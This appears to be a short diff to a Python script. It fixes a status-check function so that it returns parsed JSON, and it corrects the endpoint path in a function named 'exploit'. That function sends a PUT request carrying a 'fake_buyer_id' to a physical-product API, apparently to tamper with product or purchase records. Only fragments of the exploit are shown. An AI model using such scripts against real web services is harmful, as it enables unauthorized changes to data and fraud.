@@ -19,7 +19,7 @@ def chack_status(B_url, pid , token):
             )
 
 
-     return res
+     return res.json()
 
 
 result = chack_status(B_url, pid, token)
@@ -41,7 +41,7 @@ def exploit(B_url, pid, token, fake_buyer_id):
            }
 
 
-     res = requests.put(f"{B_url}/update/api/physical_product",
+     res = requests.put(f"{B_url}/api/physical_product/update",
         params=query_params,json=payload,
         headers=header
         )
